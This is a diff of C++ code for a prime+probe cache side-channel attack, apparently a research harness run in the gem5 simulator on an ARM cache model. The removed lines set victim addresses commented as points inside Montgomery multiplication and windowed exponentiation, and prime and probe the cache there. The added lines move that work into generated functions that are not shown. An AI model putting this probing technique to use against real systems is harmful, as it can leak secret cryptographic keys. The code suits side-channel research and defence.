@@ -12,37 +12,37 @@
 #include <sys/types.h>
 #include <sys/stat.h>
 
+#include "main.hh"
+
+volatile bool USR_READY=false;
+volatile bool USR_FINISH=false;
+std::array<QuietCacheAccess<PpSynResult_t>,ARRAY_SIZE> array;
 
 
 
-template<typename T,size_t set_size=1024,size_t offset=0>
-struct QuietCacheAccess{
-    char set_alloc[set_size];
-    T& operator() (){
-        return *reinterpret_cast<T*>(&set_alloc[offset]);
-    }
-};
-volatile bool ready=false;
-volatile bool finish=false;
 void main_attack();
-std::array<QuietCacheAccess<PpSynResult_t>,800000> array;//700000
-PpVictim_t* vic1,*vic2;
-PpVictim_t* vic3;
-PpVictim_t* vic4;
-PpVictim_t* vic5;
-PpVictim_t* vic6;
+
 PpCacheInfo_t ci;
 PpTask_t* ta;
+
+//in generated/core.cpp
+void victim_init(PpTask_t* ta);
+size_t attack_core_loop(PpTask_t* ta);
+
+
+
+
 long long unsigned start,end;
 
 static void user_signal1(int no){
     printf("signal received:USR1\n");
-    ready=true;
+    USR_READY=true;
 }
 static void user_signal2(int no){
     printf("signal received:USR2\n");
-    finish=true;
+    USR_FINISH=true;
 }
+
 int main(int argc, char* argv[]) {
     if(signal(SIGUSR1, user_signal1) == SIG_ERR){
         printf("signal error\n");
@@ -56,31 +56,15 @@ int main(int argc, char* argv[]) {
    ci=PpCacheInfo_ARMinit(PP_1MB,16);
    ta=PpTask_init(&ci);
    ta->aberrant_ct=300;
-   //PpTask_t* ta=PpTask_init(&ci,0x60624C0,PP_VICTIM_PHYS);
-   vic1=PpVictim_init(0x60c3cc0,PP_VICTIM_PHYS);//start of mont mul
-   vic2=PpVictim_init(0x6063080,PP_VICTIM_PHYS);//0x6063080->before the continue when skipping zero (start of window)
-   vic3=PpVictim_init(0x60c3d00,PP_VICTIM_PHYS);//after the window computing (during the Wbits dependant multiplication) (end of window)
-   //montmut 0x6061ba4(0x6061b80) -> 0x6061c50 (0x6061c40) -> 0x6061c24 (0x6061c00) 
-   //vic4=PpVictim_init(0x6062400,PP_VICTIM_PHYS);
    
-   //vic5=PpVictim_init(0x6062480,PP_VICTIM_PHYS);
-   //0x60623C0-> start of while loop
-   //0x6066240 -> memset loop (memset is only called by Mont_mul when in loop)
-   //60624c0 wbits building (inside window)
-   // 0x6061b00 start of montmul: 6061b80:for loop
+   //
+    victim_init(ta);
+   //
 
-   //vic6=PpVictim_init(0x6062540,PP_VICTIM_PHYS);// 0x6062280 -> mpi exp precompute loop 1<<wsize times
-   PpTask_dbg(ta);
-   PpTask_prime_victim(ta,vic1,PP_TRUE);
-   PpTask_prime_victim(ta,vic2,PP_TRUE);
-   PpTask_prime_victim(ta,vic3,PP_TRUE);
-   //PpTask_prime_addr(ta,vic4,PP _TRUE);
-   //PpTask_prime_addr(ta,vic5,PP_TRUE);
-   //PpTask_prime_addr(ta,vic6,PP_TRUE);
-   //m5_roi();
+    //preloading TLB
     register size_t i;
     i=0;
-    while(!ready){
+    while(!USR_READY){
         auto& a=array[i];
         auto& ap=a();
         ap.victim_addr=0xdeadbeef;
@@ -98,51 +82,10 @@ void main_attack() {
     std::cout<<"start tick:"<<m5_rpns()<<std::endl;
     arm_v8_timing_init();
    while(1){
-       register size_t i asm("x27");
-       i=0;
-       while(i<array.size()){
-           auto& a=array[i];
-            switch (i%3)
-            {
-            case 0:
-                PpTask_probe_victim(ta,vic1);
-                PpTask_victim_result_quiet_dbg(ta,vic1,&a());
-                //PpVictim_invert_dir(vic1);
-                break;
-            case 1:
-                PpTask_probe_victim(ta,vic2);
-                PpTask_victim_result_quiet_dbg(ta,vic2,&a());
-                //PpVictim_invert_dir(vic2);
-                break;
-            case 2:
-                PpTask_probe_victim(ta,vic3);
-                PpTask_victim_result_quiet_dbg(ta,vic3,&a());
-                //PpVictim_invert_dir(vic3);
-                break;
-            case 3:
-                PpTask_probe_victim(ta,vic4);
-                PpTask_victim_result_quiet_dbg(ta,vic4,&a());
-                PpVictim_invert_dir(vic4);
-                break;
-            case 4:
-                PpTask_probe_victim(ta,vic5);
-                PpTask_victim_result_quiet_dbg(ta,vic5,&a());
-                PpVictim_invert_dir(vic5);
-                break;
-            case 5:
-            default:
-                PpTask_probe_victim(ta,vic6);
-                PpTask_victim_result_quiet_dbg(ta,vic6,&a());
-                break;
-            }
-        last_i=++i;
-        if(finish) break;
-       }
-       
-       //f_out.open("output",std::ios::out);
-       //f_out<<"output batch:"<<std::endl;
+
+       last_i=attack_core_loop(ta);
+
        std::cout<<"outputing batch"<<std::endl;
-       int j=0;
        size_t curr_offset=0;
        for(size_t j=0;j<last_i;j++){
            auto a=array[j];
@@ -151,7 +94,7 @@ void main_attack() {
            }
            //std::stringstream ss;
            //ss<<"["<<j<<"]"<<std::hex<<a().victim_addr<<std::dec<<":["<<a().start<<","<<a().end<<"]>m="<<a().max<<",av="<<a().average<<",sec="<<a().sec_max<<";"<<std::endl;
-           size_t len=snprintf(buffer,255,"[%i]%lx:[%li,%li]>m=%li,av=%li,sec=%li;\n",j,
+           size_t len=snprintf(buffer,255,"[%li]%lx:[%li,%li]>m=%li,av=%li,sec=%li;\n",j,
            a().victim_addr,
            a().start,a().end,
            a().max,a().average,a().sec_max
@@ -164,9 +107,6 @@ void main_attack() {
        std::cout<<"batch finish"<<std::endl;
        //f_out.close();
        m5_exit(0);
-        PpTask_prime_victim(ta,vic1,PP_FALSE);
-        PpTask_prime_victim(ta,vic2,PP_FALSE);
-        PpTask_prime_victim(ta,vic3,PP_FALSE);
    }
    //m5_roi();
    while(1){
